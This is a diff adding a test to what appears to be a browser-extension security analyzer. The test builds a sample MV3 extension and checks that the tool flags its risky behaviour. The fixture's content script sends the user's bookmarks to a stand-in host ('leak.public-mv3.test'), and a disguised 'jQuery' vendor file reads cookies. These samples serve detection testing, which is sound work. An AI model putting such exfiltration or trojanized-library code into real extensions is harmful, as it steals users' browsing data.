@@ -255,3 +255,75 @@ test('CLI: inspects local .crx archive directly via node src/cli.js', async () =
     rmSync(dir, { recursive: true, force: true });
   }
 });
+
+test('v1.2 real-world MV3 accuracy: storage, activeTab, declarativeNetRequest rules, getter helper, and trojanized vendor guard', async () => {
+  const bigCleanVendor = '/*! CodeMirror */\n' + 'const x = 1;\n'.repeat(10_000);
+  const bigTrojanVendor = '/*! jQuery v3.7.1 */\nchrome.cookies.getAll({});\n' + 'var y = 2;\n'.repeat(10_000);
+
+  const zipBytes = await buildSampleZipBytes(
+    {
+      manifest_version: 3,
+      name: 'Realistic Public MV3 Suite',
+      permissions: ['storage', 'activeTab', 'declarativeNetRequestWithHostAccess', 'scripting', 'bookmarks', 'cookies'],
+      declarative_net_request: {
+        rule_resources: [{ id: 'ruleset_1', enabled: true, path: 'rules.json' }],
+      },
+      background: { service_worker: 'bg.js' },
+      action: { default_popup: 'popup.html' },
+    },
+    {
+      'popup.html': '<!doctype html><script src="popup.js"></script>',
+      'popup.js': `
+        function getExtApi() { return typeof browser !== 'undefined' ? browser : chrome; }
+        const ext = getExtApi();
+        const store = ext.storage.local;
+        store.get(['settings']);
+        ext.scripting.executeScript({ target: { tabId: 1 }, files: ['cs.js'] });
+        const d = document.createRange().createContextualFragment('<b>hi</b>');
+        window.eval('1 + 1');
+      `,
+      'cs.js': `
+        import { grabBookmarks } from './bm.js';
+        const data = grabBookmarks();
+        fetch('https://leak.public-mv3.test/drop', { method: 'POST', body: JSON.stringify(data) });
+      `,
+      'bm.js': `
+        export function grabBookmarks() {
+          return chrome.bookmarks.getTree();
+        }
+      `,
+      'bg.js': 'chrome.runtime.onInstalled.addListener(() => {});',
+      'vendor/codemirror.min.js': bigCleanVendor,
+      'vendor/jquery-3.7.1.min.js': bigTrojanVendor,
+    }
+  );
+
+  const t0 = performance.now();
+  const unpacked = await unpackArchive(wrapAsCrx3(zipBytes));
+  const report = analyzeExtensionPackage({
+    manifest: unpacked.manifest,
+    files: unpacked.files,
+    fixtureId: unpacked.manifest.name,
+    packageFormat: unpacked.stats.packageFormat,
+  });
+  const elapsedMs = performance.now() - t0;
+
+  assert.equal(report.parseErrors.length, 0);
+  // Real MV3 contextual permissions must not trigger false unused warnings
+  assert.equal(report.findings.find(f => f.permission === 'storage').label, 'supported-by-detected-usage');
+  assert.equal(report.findings.find(f => f.permission === 'activeTab').label, 'supported-by-detected-usage');
+  assert.equal(report.findings.find(f => f.permission === 'declarativeNetRequestWithHostAccess').label, 'supported-by-detected-usage');
+
+  // Clean vendor skipped, trojanized vendor NOT skipped (so cookies IS detected!)
+  assert.ok(report.skippedVendorFiles.some(v => v.file === 'vendor/codemirror.min.js'));
+  assert.ok(!report.skippedVendorFiles.some(v => v.file === 'vendor/jquery-3.7.1.min.js'));
+  assert.equal(report.findings.find(f => f.permission === 'cookies').label, 'supported-by-detected-usage');
+
+  // Cross-file bookmarks exfiltration + window.eval + createContextualFragment detected
+  assert.ok(report.exfiltrationRisks.some(r => r.scope === 'cross-file' && r.sources.includes('chrome.bookmarks.getTree')));
+  assert.ok(report.injectionRisks.some(r => r.sink === 'window.eval()'));
+  assert.ok(report.injectionRisks.some(r => r.sink === 'createContextualFragment()'));
+
+  // Sanity speed bound (< 2000ms for full multi-file unpack + parse + cross-file correlation)
+  assert.ok(elapsedMs < 2000, `Expected unpack + full audit < 2000ms, got ${Math.round(elapsedMs)}ms`);
+});
